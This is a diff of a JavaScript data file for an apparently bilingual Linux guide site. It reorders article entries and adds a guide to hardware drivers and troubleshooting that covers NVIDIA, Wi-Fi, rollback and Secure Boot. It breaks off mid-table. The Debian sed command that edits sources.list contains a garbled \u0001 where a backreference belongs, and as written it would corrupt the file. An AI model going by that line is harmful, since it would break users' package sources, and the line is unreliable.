@@ -4828,7 +4828,7 @@ LP.data.addArticles([
   {
     id: "build-your-own-home-server",
     category: "network-server",
-    order: 22,
+    order: 12,
     icon: "server",
     tone: "teal",
     published: "2026-12-23",
@@ -8530,7 +8530,7 @@ LP.data.addArticles([
   {
     id: "bios-uefi-guide",
     category: "install-hardware",
-    order: 11,
+    order: 14,
     icon: "cpu",
     tone: "plum",
     published: "2026-12-25",
@@ -9831,7 +9831,7 @@ LP.data.addArticles([
   {
     id: "privacy-and-security-guide",
     category: "privacy-security",
-    order: 20,
+    order: 25,
     icon: "lock",
     tone: "ink",
     published: "2026-12-25",
@@ -12085,7 +12085,7 @@ LP.data.addArticles([
   {
     id: "linux-terminal-guide",
     category: "terminal-containers",
-    order: 13,
+    order: 23,
     icon: "terminal",
     tone: "ink",
     published: "2026-12-25",
@@ -13698,7 +13698,7 @@ LP.data.addArticles([
 {
     id: "best-40-open-source-llms",
     category: "ai",
-    order: 18,
+    order: 4,
     icon: "zap",
     tone: "ink",
     published: "2026-12-25",
@@ -14898,7 +14898,7 @@ LP.data.addArticles([
   {
     "id": "free-your-phone-android-guide",
     "category": "privacy-security",
-    "order": 19,
+    "order": 22,
     "icon": "smartphone",
     "tone": "teal",
     "published": "2026-12-26",
@@ -16825,7 +16825,7 @@ LP.data.addArticles([
   {
     "id": "docker-and-containers-guide",
     "category": "terminal-containers",
-    "order": 9,
+    "order": 16,
     "icon": "box",
     "tone": "ink",
     "published": "2026-12-26",
@@ -17985,7 +17985,7 @@ LP.data.addArticles([
   {
     "id": "revive-old-laptop-linux-guide",
     "category": "install-hardware",
-    "order": 4,
+    "order": 24,
     "icon": "monitor",
     "tone": "amber",
     "published": "2026-12-26",
@@ -19080,7 +19080,7 @@ LP.data.addArticles([
   {
     "id": "opsec-and-digital-privacy-guide",
     "category": "privacy-security",
-    "order": 24,
+    "order": 18,
     "icon": "shield-check",
     "tone": "plum",
     "published": "2026-12-26",
@@ -21138,7 +21138,7 @@ LP.data.addArticles([
   {
     "id": "linux-firewall-and-networking-basics",
     "category": "network-server",
-    "order": 23,
+    "order": 7,
     "icon": "shield-check",
     "tone": "teal",
     "published": "2026-12-26",
@@ -22492,7 +22492,7 @@ LP.data.addArticles([
   {
     "id": "microsoft-office-to-libreoffice-migration",
     "category": "office-public",
-    "order": 10,
+    "order": 9,
     "icon": "file-text",
     "tone": "amber",
     "published": "2026-12-26",
@@ -23918,7 +23918,7 @@ LP.data.addArticles([
   {
     "id": "build-your-own-vpn-server",
     "category": "network-server",
-    "order": 25,
+    "order": 11,
     "icon": "lock",
     "tone": "ink",
     "published": "2026-12-26",
@@ -25428,7 +25428,7 @@ LP.data.addArticles([
   {
     "id": "public-sector-open-source-office-document-management",
     "category": "office-public",
-    "order": 16,
+    "order": 28,
     "icon": "briefcase",
     "tone": "plum",
     "published": "2026-12-26",
@@ -26810,7 +26810,7 @@ LP.data.addArticles([
   },
   {
     "id": "windows-games-on-linux",
-    "order": 8,
+    "order": 21,
     "category": "gaming",
     "icon": "gamepad-2",
     "tone": "amber",
@@ -28117,7 +28117,7 @@ LP.data.addArticles([
   },
   {
     "id": "linux-game-console",
-    "order": 7,
+    "order": 26,
     "category": "gaming",
     "icon": "monitor",
     "tone": "teal",
@@ -29282,7 +29282,7 @@ LP.data.addArticles([
   },
   {
     "id": "local-ai-image-generation",
-    "order": 12,
+    "order": 20,
     "category": "ai",
     "icon": "image",
     "tone": "ink",
@@ -30670,7 +30670,7 @@ LP.data.addArticles([
   },
   {
     "id": "25-linux-terminal-tools",
-    "order": 15,
+    "order": 17,
     "category": "terminal-containers",
     "icon": "terminal",
     "tone": "teal",
@@ -31739,7 +31739,7 @@ LP.data.addArticles([
   {
     "id": "virtual-machines-kvm-qemu-gpu-passthrough",
     "category": "install-hardware",
-    "order": 21,
+    "order": 10,
     "icon": "cpu",
     "tone": "teal",
     "published": "2026-12-26",
@@ -32954,7 +32954,7 @@ LP.data.addArticles([
   {
     "id": "linux-backup-and-data-recovery",
     "category": "privacy-security",
-    "order": 17,
+    "order": 15,
     "icon": "hard-drive",
     "tone": "ink",
     "published": "2026-12-26",
@@ -34240,7 +34240,7 @@ LP.data.addArticles([
   {
     "id": "self-hosted-email-server",
     "category": "network-server",
-    "order": 14,
+    "order": 27,
     "icon": "mail",
     "tone": "teal",
     "published": "2026-12-26",
@@ -35590,6 +35590,3051 @@ LP.data.addArticles([
                 "text": {
                   "tr": "Sertifika alma, otomatik yenileme ve sınırlar hakkında resmî belgeler.",
                   "en": "Official documentation on issuing certificates, automatic renewal, and rate limits."
+                }
+              }
+            ]
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "linux-hardware-drivers-troubleshooting",
+    "category": "install-hardware",
+    "order": 13,
+    "icon": "cpu",
+    "tone": "teal",
+    "published": "2026-12-26",
+    "updated": "2026-12-26",
+    "readingTime": 35,
+    "level": {
+      "tr": "Orta",
+      "en": "Intermediate"
+    },
+    "title": {
+      "tr": "Linux'ta Donanım Sürücüleri ve Sorun Giderme: NVIDIA, Wi-Fi, Yazıcı, Bluetooth ve Kernel Modülleri",
+      "en": "Linux Hardware Drivers and Troubleshooting: NVIDIA, Wi-Fi, Printers, Bluetooth, and Kernel Modules"
+    },
+    "summary": {
+      "tr": "Linux'ta donanım sürücülerini anlamak ve sorun çözmek için orta seviye bir rehber: kernel modülleri, firmware, udev ve teşhis araçları; NVIDIA, Wi-Fi, Bluetooth, yazıcı ve tarayıcı sorunları; güvenli değişiklik, geri alma, Secure Boot, DKMS ve ayrıntılı sorun giderme tabloları.",
+      "en": "An intermediate guide to understanding hardware drivers and troubleshooting on Linux: kernel modules, firmware, udev, and diagnostic tools; NVIDIA, Wi-Fi, Bluetooth, printer, and scanner fixes; safe changes, rollback, Secure Boot, DKMS, and detailed troubleshooting tables."
+    },
+    "highlights": {
+      "tr": [
+        "Kernel modülleri, firmware, udev ve kullanıcı alanı sürücüleri arasındaki farkı netleştiren sağlam bir model",
+        "NVIDIA, Wi-Fi, Bluetooth, yazıcı ve tarayıcı sorunları için adım adım komutlar ve yapılandırma örnekleri",
+        "Secure Boot, MOK imzalama, DKMS, initramfs ve güvenli geri alma yöntemleri",
+        "Siyah ekran, algılanmayan Wi-Fi, çalışmayan yazıcı ve yüklenmeyen modül için sorun giderme tablosu"
+      ],
+      "en": [
+        "A solid model that separates kernel modules, firmware, udev, and userspace drivers",
+        "Step-by-step commands and configuration examples for NVIDIA, Wi-Fi, Bluetooth, printer, and scanner problems",
+        "Secure Boot, MOK signing, DKMS, initramfs, and safe rollback methods",
+        "A troubleshooting table for black screens, missing Wi-Fi, broken printers, and modules that fail to load"
+      ]
+    },
+    "tags": {
+      "tr": [
+        "Linux",
+        "Sürücüler",
+        "Sorun Giderme",
+        "NVIDIA",
+        "Wi-Fi",
+        "Bluetooth",
+        "CUPS",
+        "Kernel Modülleri"
+      ],
+      "en": [
+        "Linux",
+        "Drivers",
+        "Troubleshooting",
+        "NVIDIA",
+        "Wi-Fi",
+        "Bluetooth",
+        "CUPS",
+        "Kernel Modules"
+      ]
+    },
+    "sections": [
+      {
+        "id": "how-linux-drivers-work",
+        "icon": "layers",
+        "title": {
+          "tr": "Linux'ta sürücü mimarisi: çekirdek modülleri, firmware, udev ve kullanıcı alanı",
+          "en": "Driver architecture on Linux: kernel modules, firmware, udev, and userspace"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Linux'ta bir aygıtın çalışması için genellikle üç parça gerekir: çekirdek sürücüsü (aygıtla konuşan kod, çoğunlukla yüklenebilir bir kernel modülü), firmware (aygıtın kendi içine yüklenen donanım yazılımı) ve kullanıcı alanı bileşenleri (ağ yöneticisi, yazdırma sistemi, ses sunucusu gibi). Örneğin NVIDIA kartında çekirdek sürücüsü nvidia/nouveau, Wi-Fi kartında iwlwifi, ath11k veya rtw89 gibi bir sürücü, yazıcıda ise çekirdek sürücüsü çoğu zaman gerekmez: CUPS ve sürücü paketleri işi kullanıcı alanında yapar.",
+              "en": "Making a device work on Linux usually needs three pieces: a kernel driver (the code that talks to the device, usually a loadable kernel module), firmware (hardware microcode loaded into the device), and userspace components (network manager, printing system, sound server). For example an NVIDIA card uses the nvidia or nouveau kernel driver, a Wi-Fi card uses a driver such as iwlwifi, ath11k, or rtw89, and printers usually need no kernel driver at all: CUPS and driver packages do the work in userspace."
+            }
+          },
+          {
+            "type": "table",
+            "headers": {
+              "tr": [
+                "Katman",
+                "Görevi",
+                "Örnekler",
+                "Teşhis aracı"
+              ],
+              "en": [
+                "Layer",
+                "Role",
+                "Examples",
+                "Diagnostic tool"
+              ]
+            },
+            "rows": {
+              "tr": [
+                [
+                  "Kernel sürücüsü",
+                  "Donanımla doğrudan konuşur; modül olarak yüklenir.",
+                  "nvidia, nouveau, iwlwifi, btusb, uvcvideo",
+                  "lsmod, modinfo, lspci -k, dmesg"
+                ],
+                [
+                  "Firmware",
+                  "Aygıtın içine yüklenen donanım yazılımı.",
+                  "iwlwifi-*.ucode, rtl_nic/*.bin, bcm43xx",
+                  "dmesg, journalctl -k, /lib/firmware"
+                ],
+                [
+                  "Aygıt yönetimi",
+                  "Aygıt düğümlerini ve izinleri oluşturur.",
+                  "udev kuralları, /dev, /sys",
+                  "udevadm info, ls -l /dev"
+                ],
+                [
+                  "Kullanıcı alanı",
+                  "Ağ, yazdırma, ses ve güç yönetimi gibi servisler.",
+                  "NetworkManager, CUPS, BlueZ, PipeWire",
+                  "nmcli, lpstat, bluetoothctl, wpctl"
+                ],
+                [
+                  "Ara katman / DKMS",
+                  "Kaynak kodu çekirdek güncellemelerinde yeniden derler.",
+                  "rtl8821ce-dkms, NVIDIA DKMS paketleri",
+                  "dkms status, apt/dnf"
+                ]
+              ],
+              "en": [
+                [
+                  "Kernel driver",
+                  "Talks directly to hardware; loaded as a module.",
+                  "nvidia, nouveau, iwlwifi, btusb, uvcvideo",
+                  "lsmod, modinfo, lspci -k, dmesg"
+                ],
+                [
+                  "Firmware",
+                  "Hardware microcode loaded into the device.",
+                  "iwlwifi-*.ucode, rtl_nic/*.bin, bcm43xx",
+                  "dmesg, journalctl -k, /lib/firmware"
+                ],
+                [
+                  "Device management",
+                  "Creates device nodes and permissions.",
+                  "udev rules, /dev, /sys",
+                  "udevadm info, ls -l /dev"
+                ],
+                [
+                  "Userspace",
+                  "Services such as networking, printing, audio, and power.",
+                  "NetworkManager, CUPS, BlueZ, PipeWire",
+                  "nmcli, lpstat, bluetoothctl, wpctl"
+                ],
+                [
+                  "Middle layer / DKMS",
+                  "Rebuilds out-of-tree modules on kernel updates.",
+                  "rtl8821ce-dkms, NVIDIA DKMS packages",
+                  "dkms status, apt/dnf"
+                ]
+              ]
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Bu yapıyı bilmek sorun gidermeyi kolaylaştırır: aygıt hiç görünmüyorsa sorun donanım, BIOS veya PCI/USB bağlantısındadır; görünüyor ama sürücü bağlı değilse kernel modülü veya firmware eksiktir; sürücü bağlı olduğu hâlde işlev çalışmıyorsa kullanıcı alanı servisine (NetworkManager, CUPS, BlueZ, PipeWire) bakmak gerekir. Bu rehberde her sorunda bu katmanları sırayla kontrol edeceğiz. Unutmayın: aynı anda birden fazla değişiklik yapmak hatanın hangi adımdan geldiğini gizler.",
+              "en": "Knowing this structure makes troubleshooting easier: if the device is not visible at all, the problem is hardware, BIOS, or the PCI/USB connection; if it is visible but no driver is bound, the kernel module or firmware is missing; if the driver is bound but the function does not work, look at the userspace service (NetworkManager, CUPS, BlueZ, PipeWire). In this guide we check those layers in order for every problem. Remember: changing several things at once hides which step caused the failure."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Temel aygıt envanteri",
+              "en": "Basic device inventory"
+            },
+            "text": "# Kernel and distribution details\nuname -r\ncat /etc/os-release | head -4\n\n# All PCI and USB devices with the bound kernel driver\nlspci -nnk\nlsusb\n\n# Loaded kernel modules and details about one module\nlsmod | less\nmodinfo nvidia 2>/dev/null | head -20\n\n# Device-specific kernel messages (read the last lines first)\nsudo dmesg --level=err,warn | tail -50",
+            "note": {
+              "tr": "Komutların çıktısını bir sorun kaydına veya foruma eklerken seri numaraları, MAC adresleri ve anahtar bilgilerini maskeleyin. lspci -nnk çıktısındaki 'Kernel driver in use' satırı hangi sürücünün bağlı olduğunu gösterir.",
+              "en": "When attaching command output to an issue or forum post, mask serial numbers, MAC addresses, and key material. The 'Kernel driver in use' line in lspci -nnk shows which driver is bound."
+            }
+          }
+        ]
+      },
+      {
+        "id": "diagnostic-toolkit",
+        "icon": "search",
+        "title": {
+          "tr": "Teşhis araç çantası: loglar, lsmod, modinfo ve aygıt bilgisi",
+          "en": "The diagnostic toolkit: logs, lsmod, modinfo, and device information"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Sorun gidermenin ilk kuralı tahmin etmemek, ölçmektir. dmesg ve journalctl çekirdeğin aygıt hakkında ne söylediğini gösterir; lspci -nnk ve lsusb aygıtın görünüp görünmediğini ve hangi sürücünün bağlı olduğunu söyler; lsmod/modinfo modülün yüklü olup olmadığını ve parametrelerini gösterir; rfkill ise radyo sinyallerinin yazılımsal olarak kapatılıp kapatılmadığını ortaya çıkarır. Bu rehberdeki komutları çalıştırmadan önce sorunu tek cümlede tanımlayın: 'Wi-Fi kartı lsusb'de görünüyor ama ağ arayüzü oluşmuyor' gibi.",
+              "en": "The first rule of troubleshooting is to measure instead of guessing. dmesg and journalctl show what the kernel says about the device; lspci -nnk and lsusb show whether the device is visible and which driver is bound; lsmod/modinfo show whether the module is loaded and its parameters; rfkill reveals whether radios are software-blocked. Before running the commands in this guide, describe the problem in one sentence: for example, 'the Wi-Fi card appears in lsusb but no network interface appears'."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Aygıt ve log teşhisi",
+              "en": "Device and log diagnostics"
+            },
+            "text": "# Network, Bluetooth, audio, printer status at a glance\nip -br link\nnmcli device status 2>/dev/null || true\nrfkill list\nsystemctl status bluetooth --no-pager 2>/dev/null | head -12\nwpctl status 2>/dev/null | head -30\nlpstat -t 2>/dev/null | head -20\n\n# PCI/USB device details including driver and firmware errors\nlspci -nnk | grep -A3 -Ei 'vga|3d|network|audio|bluetooth'\nsudo lsusb -t\nsudo dmesg -T | grep -iE 'firmware|failed|error|iwlwifi|rtw|btusb|nvidia' | tail -40\n\n# Boot-time kernel log (previous boot helps if the system broke after an update)\njournalctl -k -b --no-pager | tail -80\njournalctl -k -b -1 --no-pager | tail -80",
+            "note": {
+              "tr": "Eski bir çekirdeğe geri dönmek için GRUB menüsünden önceki sürümü seçebilirsiniz; journalctl -k -b -1 önceki açılışın çekirdek günlüğünü okur. Sistem hiç açılmıyorsa canlı USB'den chroot ile logları inceleyin.",
+              "en": "You can boot the previous kernel from the GRUB menu to roll back; journalctl -k -b -1 reads the kernel log of the previous boot. If the system does not boot at all, inspect the logs from a live USB using chroot."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "İnternet bağlantısı hiç yoksa veya grafik arayüz açılmıyorsa ikinci bir cihazdan (telefon, başka bilgisayar) komutları ve hata mesajlarını araştırmak için hazır olun. Canlı USB, her Linux kullanıcısının kurtarma çantasında bulunmalıdır; sürücü denemelerinden önce verilerinizi yedekleyin ve mümkünse Timeshift veya Btrfs anlık görüntüsü alın. Bu rehberdeki işlemler yönetici (sudo) yetkisi ister ve kalıcı yapılandırma değiştirir; her adımdan sonra ilgili servisi yeniden başlatıp sonucu doğrulamayı alışkanlık hâline getirin.",
+              "en": "If there is no internet connection at all or the graphical interface will not start, have a second device (phone, another computer) ready to look up commands and error messages. A live USB belongs in every Linux user's recovery kit; back up your data before driver experiments and take a Timeshift or Btrfs snapshot when possible. The operations in this guide require administrator (sudo) privileges and change persistent configuration; make it a habit to restart the relevant service and verify the result after each step."
+            }
+          }
+        ]
+      },
+      {
+        "id": "safe-changes-and-rollback",
+        "icon": "shield-check",
+        "title": {
+          "tr": "Güvenli değişiklik: anlık görüntü, canlı USB, TTY ve geri alma",
+          "en": "Safe changes: snapshots, live USB, TTY, and rollback"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Sürücü değişiklikleri sistemin açılmamasına yol açabilir; bu yüzden her denemeden önce geri dönüş planı hazırlayın. Masaüstü sistemlerde Timeshift veya Btrfs anlık görüntüsü almak, sunucularda ise yapılandırma dosyalarını ve paket listesini yedeklemek iyi bir başlangıçtır. Grafik arayüz çökerse Ctrl+Alt+F3 ile bir metin konsoluna (TTY) geçip oturum açabilir, sorunlu paketi kaldırabilir veya sürücüyü devre dışı bırakabilirsiniz. Sistem hiç açılmıyorsa GRUB'dan eski çekirdeği seçmek ya da canlı USB ile chroot yapmak gerekir.",
+              "en": "Driver changes can stop a system from booting, so prepare a rollback plan before every attempt. On desktops take a Timeshift or Btrfs snapshot; on servers back up configuration files and the package list. If the graphical session crashes, switch to a text console (TTY) with Ctrl+Alt+F3, log in, and remove the problematic package or disable the driver. If the system does not boot, select the previous kernel in GRUB or use a live USB with chroot."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Değişiklik öncesi yedek ve geri alma temelleri",
+              "en": "Pre-change backup and rollback basics"
+            },
+            "text": "# Record the current package state and kernel list (Debian/Ubuntu)\ndpkg -l | grep -E 'linux-image|nvidia|firmware' > ~/driver-state-before.txt\nuname -a >> ~/driver-state-before.txt\n\n# Take a system snapshot if available\nsudo timeshift --create --comments \"Before driver change\" 2>/dev/null || true\n\n# Keep a previous working kernel installed; never remove the running kernel\napt-mark hold linux-image-$(uname -r) 2>/dev/null || true\n\n# Check free space before downloading drivers or firmware\ndf -h /\n\n# Inspect boot entries and available kernels\ngrep -Ei 'menuentry|submenu' /boot/grub/grub.cfg | head -20",
+            "note": {
+              "tr": "Kaldırılan bir çekirdeği veya sürücüyü geri getirmek için önce /etc/default/grub veya GRUB menüsündeki eski sürümü deneyin. Canlı USB'den chroot yapmak için bölümü bağlayıp 'sudo mount --bind /dev /mnt/dev' gibi bağlamalarla sistemi onarabilirsiniz; deneyimli değilseniz önce verilerinizi kopyalayın.",
+              "en": "To recover a removed kernel or driver, first try the previous entry in the GRUB menu or /etc/default/grub. From a live USB you can repair the system by mounting the partition and using bind mounts such as 'sudo mount --bind /dev /mnt/dev'; if you are not experienced, copy your data first."
+            }
+          },
+          {
+            "type": "callout",
+            "tone": "warn",
+            "title": {
+              "tr": "SSH oturumunda ağ sürücüsünü yeniden başlatmayın",
+              "en": "Do not restart the network driver inside an SSH session"
+            },
+            "text": {
+              "tr": "Uzak bir sunucuda Wi-Fi veya Ethernet sürücüsünü kaldırıp yüklemek bağlantınızı kesebilir. Bu işlemleri sunucu konsolu, IPMI veya fiziksel erişim varken yapın; yoksa bir hata sizi sistemden kilitleyebilir. Ayrıca her değişiklikten sonra 'systemctl reboot' yerine önce servisi yeniden başlatıp sonucu gözlemleyin.",
+              "en": "Removing and reloading a Wi-Fi or Ethernet driver on a remote server can cut your connection. Do these operations with server console, IPMI, or physical access available; otherwise a mistake can lock you out. Also, instead of rebooting after every change, first reload the service and observe the result."
+            }
+          }
+        ]
+      },
+      {
+        "id": "nvidia",
+        "icon": "monitor",
+        "title": {
+          "tr": "NVIDIA sürücüleri: doğru sürüm, kurulum, Secure Boot ve dizüstü hibrit grafik",
+          "en": "NVIDIA drivers: the right version, installation, Secure Boot, and laptop hybrid graphics"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "NVIDIA ekran kartları Linux'ta üç sürücü seçeneğiyle çalışır: açık kaynak nouveau (temel görüntü, zayıf 3D ve oyun performansı), NVIDIA'nın kapalı kaynak sürücüsü (CUDA, oyun, video kodlama için tam destek) ve yeni kartlarda açık çekirdek modüllü nvidia-open paketi. Masaüstü kullanımı, oyun ve yaratıcı uygulamalar için çoğu kullanıcıya kapalı kaynak sürücü önerilir; sunucularda yalnızca hesaplama (CUDA) gerekiyorsa sürücü sürümünü uygulamanın belgelediği sürüme sabitleyin. Kurulumdan önce kart modelini öğrenin: lspci -nnk | grep -A3 -i vga.",
+              "en": "NVIDIA graphics cards have three driver options on Linux: open-source nouveau (basic display, weak 3D and gaming performance), NVIDIA's proprietary driver (full support for CUDA, gaming, and video encoding), and the nvidia-open package with open kernel modules on newer cards. For desktop use, gaming, and creative applications most users should choose the proprietary driver; on servers that only need compute (CUDA), pin the driver version documented by the application. Learn the card model first: lspci -nnk | grep -A3 -i vga."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "NVIDIA sürücüsü kurulumu (dağıtıma göre)",
+              "en": "NVIDIA driver installation (by distribution)"
+            },
+            "text": "# Identify the card and the current driver in use\nlspci -nnk | grep -A3 -Ei 'vga|3d'\nnvidia-smi 2>/dev/null || echo \"NVIDIA driver is not active\"\n\n# Ubuntu / Linux Mint: recommended driver via the distribution helper\nubuntu-drivers devices\nsudo ubuntu-drivers autoinstall\n# Or install a specific branch, for example: sudo apt install nvidia-driver-580\n\n# Debian 12/13: enable non-free firmware and install the driver package\nsudo sed -i 's/^deb \\(.*\\) main.*$/deb \u0001 main contrib non-free non-free-firmware/' /etc/apt/sources.list 2>/dev/null || true\nsudo apt update\nsudo apt install -y linux-headers-$(uname -r) nvidia-driver firmware-misc-nonfree\n\n# Fedora: enable RPM Fusion and install the driver\n# sudo dnf install https://download1.rpmfusion.org/free/fedora/rpmfusion-free-release-$(rpm -E %fedora).noarch.rpm\n# sudo dnf install https://download1.rpmfusion.org/nonfree/fedora/rpmfusion-nonfree-release-$(rpm -E %fedora).noarch.rpm\n# sudo dnf install akmod-nvidia xorg-x11-drv-nvidia-cuda\n\n# Arch Linux: install the matching branch (nvidia-open for newer cards)\n# sudo pacman -S nvidia-open nvidia-utils nvidia-settings\n\n# Reboot, then verify that the kernel module and userspace tools agree\nsudo reboot\nnvidia-smi\nlsmod | grep -E '^nvidia'",
+            "note": {
+              "tr": "Kurulumdan sonra nvidia-smi komutu bir hata verirse veya 'No devices were found' derse Secure Boot, çekirdek modülü uyumsuzluğu ya da yanlış sürücü dalı olabilir. nvidia-smi ile /proc/driver/nvidia/version sürümlerini karşılaştırın; uyuşmuyorsa sistemi yeniden başlatın.",
+              "en": "If nvidia-smi errors or says 'No devices were found' after installation, suspect Secure Boot, a kernel-module mismatch, or the wrong driver branch. Compare the versions in nvidia-smi and /proc/driver/nvidia/version; if they differ, reboot."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Secure Boot açıksa NVIDIA'nın imzasız DKMS modülü yüklenmez; modprobe 'Key was rejected by service' veya 'module verification failed' hatası verir. Bunu çözmek için modülü MOK (Machine Owner Key) ile imzalayın: Ubuntu'da kurulum sırasında parola belirleyip yeniden başlattıktan sonra MOK Manager ekranında kaydı onaylayın; sonrasında mokutil --sb-state ile durumu kontrol edin. Wayland oturumlarında düzgün çalışma için nvidia-drm.modeset=1 çekirdek parametresi gerekir (yeni sürücülerde varsayılan olabilir). Kurulum sonrası siyah ekran alırsanız TTY'ye geçip 'sudo apt purge nvidia-*' ile temizleyip nouveau'ya dönebilirsiniz.",
+              "en": "With Secure Boot enabled, NVIDIA's unsigned DKMS module is not loaded; modprobe reports 'Key was rejected by service' or 'module verification failed'. Sign the module with a MOK (Machine Owner Key): on Ubuntu set a password during installation, reboot, and confirm enrolment in MOK Manager; then check with mokutil --sb-state. Wayland sessions need the nvidia-drm.modeset=1 kernel parameter for proper operation (newer drivers may enable it by default). If you get a black screen after installation, switch to a TTY and remove the driver with 'sudo apt purge nvidia-*' to return to nouveau."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "NVIDIA sorun giderme ve hibrit grafik",
+              "en": "NVIDIA troubleshooting and hybrid graphics"
+            },
+            "text": "# Check Secure Boot state and MOK enrolment\nmokutil --sb-state\nmokutil --list-enrolled | head -30\n\n# Confirm which module is loaded instead of nvidia (nouveau conflict is common)\nlsmod | grep -E 'nvidia|nouveau'\ncat /proc/driver/nvidia/version 2>/dev/null || true\n\n# Kernel messages about the NVIDIA module\nsudo dmesg -T | grep -iE 'nvidia|nouveau|mok|module verification' | tail -40\n\n# Laptop with Intel/AMD iGPU + NVIDIA dGPU (PRIME offload)\nglxinfo -B 2>/dev/null | grep -Ei 'renderer|vendor' || true\nprime-run glxinfo -B 2>/dev/null | grep -Ei 'renderer|vendor' || true\n# Run an application on the NVIDIA GPU:\n# prime-run %command%   (Steam launch option) or: __NV_PRIME_RENDER_OFFLOAD=1 glxinfo -B\n\n# Emergency recovery via a text console (Ctrl+Alt+F3), then:\n# sudo apt purge '^nvidia-.*' && sudo apt autoremove\n# sudo reboot",
+            "note": {
+              "tr": "nvidia-smi çalışıyor ama oyunlar entegre grafikte çalışıyorsa prime-run veya __NV_PRIME_RENDER_OFFLOAD=1 kullanın. Dizüstülerde güç tüketimi için runtime PM ve sürücü sürümü uyumu önemlidir; kararsızlıkta önce dağıtımınızın önerdiği sürümü deneyin.",
+              "en": "If nvidia-smi works but games run on the integrated GPU, use prime-run or __NV_PRIME_RENDER_OFFLOAD=1. On laptops, runtime power management and driver-version compatibility matter; if unstable, try the driver version recommended by your distribution first."
+            }
+          }
+        ]
+      },
+      {
+        "id": "wifi",
+        "icon": "wifi",
+        "title": {
+          "tr": "Wi-Fi: firmware, sürücü, rfkill ve ağ yöneticisi sorunları",
+          "en": "Wi-Fi: firmware, driver, rfkill, and network-manager problems"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Wi-Fi sorunlarının çoğu üç başlıkta toplanır: kart hiç görünmüyor (lsusb/lspci çıktısında yok), kart görünüyor ama arayüz oluşmuyor (firmware veya sürücü eksik) ya da arayüz var ama bağlantı kurulmuyor (rfkill, NetworkManager, DNS veya şifreleme ayarı). Önce rfkill list çıktısında 'Soft blocked: yes' olup olmadığına bakın; klavyedeki uçak modu tuşu veya bir servis radyoyu kapatmış olabilir. Ardından kartın PCI/USB kimliğini (lspci -nn / lsusb) ve dmesg'deki firmware hatalarını kontrol edin.",
+              "en": "Most Wi-Fi problems fall into three groups: the card is not visible at all (missing from lsusb/lspci), the card is visible but no interface appears (missing firmware or driver), or the interface exists but cannot connect (rfkill, NetworkManager, DNS, or encryption settings). First check rfkill list for 'Soft blocked: yes'; the airplane-mode key or a service may have disabled the radio. Then check the card's PCI/USB ID (lspci -nn / lsusb) and firmware errors in dmesg."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Wi-Fi teşhisi ve yaygın düzeltmeler",
+              "en": "Wi-Fi diagnostics and common fixes"
+            },
+            "text": "# Is the radio blocked in software or hardware?\nrfkill list\nsudo rfkill unblock wifi\n\n# Which interface exists and what does NetworkManager think?\nip -br link\nnmcli radio\nnmcli device status\nnmcli device wifi list\n\n# Identify the exact chip and the driver in use\nlspci -nnk | grep -A3 -Ei 'network|wireless'\nlsusb | grep -Ei 'wireless|wlan|bluetooth'\nlspci -nnk -s 0000:03:00.0 2>/dev/null || true\n\n# Firmware and driver load messages\nsudo dmesg -T | grep -iE 'firmware|iwlwifi|ath|rtw|mt79|b43|brcm|wlan' | tail -40\n\n# Reload the driver (replace iwlwifi with your actual module from lsmod)\nsudo modprobe -r iwlwifi && sudo modprobe iwlwifi\n\n# Disable power saving if the connection drops (NetworkManager)\nnmcli connection modify \"MyWiFi\" wifi.powersave 2\nnmcli connection up \"MyWiFi\"",
+            "note": {
+              "tr": "Firmware hatası görürseniz linux-firmware paketinin güncel olduğundan emin olun. Broadcom kartlarda bcmwl-kernel-source veya firmware-b43-installer, Realtek USB/kartlarda dkms sürücüleri gerekebilir; hangisinin gerektiğini kartın PCI/USB kimliğiyle arayın. 'MyWiFi' yerine kendi bağlantı profilinizin adını yazın.",
+              "en": "If you see firmware errors, make sure linux-firmware is current. Broadcom cards may need bcmwl-kernel-source or firmware-b43-installer; some Realtek USB/cards need DKMS drivers; search by the card's PCI/USB ID to know which. Replace 'MyWiFi' with your own connection profile name."
+            }
+          },
+          {
+            "type": "table",
+            "headers": {
+              "tr": [
+                "Belirti",
+                "Olası neden",
+                "Çözüm"
+              ],
+              "en": [
+                "Symptom",
+                "Likely cause",
+                "Fix"
+              ]
+            },
+            "rows": {
+              "tr": [
+                [
+                  "Kart lsusb/lspci'de yok",
+                  "Donanım bağlantısı, BIOS'ta kapatma veya USB portu.",
+                  "Farklı port deneyin, BIOS'ta Wireless/WLAN ayarını açın, lspci -nnk çıktısını kontrol edin."
+                ],
+                [
+                  "Kart var, arayüz yok",
+                  "Firmware eksik veya sürücü modülü yüklenmiyor.",
+                  "dmesg'de firmware satırını okuyun, linux-firmware paketini güncelleyin; modprobe çıktısını inceleyin."
+                ],
+                [
+                  "Soft blocked: yes",
+                  "Uçak modu, klavye kısayolu veya yazılım kilidi.",
+                  "sudo rfkill unblock wifi; NetworkManager radyosunu nmcli radio wifi on ile açın."
+                ],
+                [
+                  "Bağlanıyor ama internet yok",
+                  "DNS, yönlendirme veya VPN sorunu.",
+                  "ip route, resolvectl status ve nmcli connection show çıktılarını kontrol edin."
+                ],
+                [
+                  "Bağlantı sürekli kopuyor",
+                  "Güç tasarrufu veya sürücü hatası.",
+                  "wifi.powersave 2 ayarlayın; dmesg'de firmware reset hatası olup olmadığına bakın."
+                ],
+                [
+                  "Çok yavaş hız",
+                  "Zayıf sinyal, 2.4 GHz kalabalığı veya düşük bağlantı hızı.",
+                  "iw dev wlan0 link ve nmcli device wifi list ile sinyal/kanal bilgisine bakın; 5 GHz bandını deneyin."
+                ]
+              ],
+              "en": [
+                [
+                  "Card missing from lsusb/lspci",
+                  "Hardware connection, disabled in BIOS, or USB port.",
